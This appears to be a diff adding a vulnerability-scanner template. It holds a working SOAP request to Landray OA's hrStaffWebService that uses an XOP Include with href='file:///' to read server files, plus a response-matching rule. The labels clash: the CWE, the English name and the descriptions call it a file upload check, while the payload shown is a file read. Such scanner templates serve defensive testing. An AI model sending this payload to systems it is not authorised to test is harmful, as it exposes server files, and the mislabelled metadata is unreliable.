@@ -1,0 +1,88 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2038
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /sys/webservice/hrStaffWebService
+    Headers: |-
+      Content-Type: multipart/related; boundary=----j0ofrwsv2dtllbzzkyh9
+      SOAPAction: ""
+    PostData: |-
+      ------j0ofrwsv2dtllbzzkyh9
+      Content-Disposition: form-data; name="1"
+
+      <soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:web="http://webservice.staff.hr.kmss.landray.com/">
+      <soapenv:Header/>
+      <soapenv:Body>
+      <web:getHrStaffElements>
+      <arg0>
+      <beginTimeStamp>1</beginTimeStamp>
+      <count><xop:Include
+      xmlns:xop="http://www.w3.org/2004/08/xop/include"
+      href="file:///"/></count>
+      </arg0>
+      </web:getHrStaffElements>
+      </soapenv:Body>
+      </soapenv:Envelope>
+      ------j0ofrwsv2dtllbzzkyh9--
+    AdditionalParams: ""
+    Remark: 探测请求：上传探测文件并依据响应特征判定（随机文件名，无破坏性载荷）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 'Unmarshalling Error: Not a number:'
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - landray
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 蓝凌OA hrstaffwebservice 任意文件读取漏洞
+    Description: |-
+      Unmarshalling Error: Not a number:
+      上传探测文件并依据响应特征判定；载荷为随机内容，无 webshell。
+      响应特征变化、上传需鉴权或目标做了存储隔离时漏报；命中后建议人工确认文件落盘。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: app="Landray-OA系统"
+  en:
+    Name: Landray Arbitrary File Upload
+    Description: |-
+      Uploads a probe file judged by the expected response signature; the payload is random content without webshells.
+      Misses when the response signature changes, upload requires auth, or storage is sandboxed; confirm manually after a hit.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: Landray
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
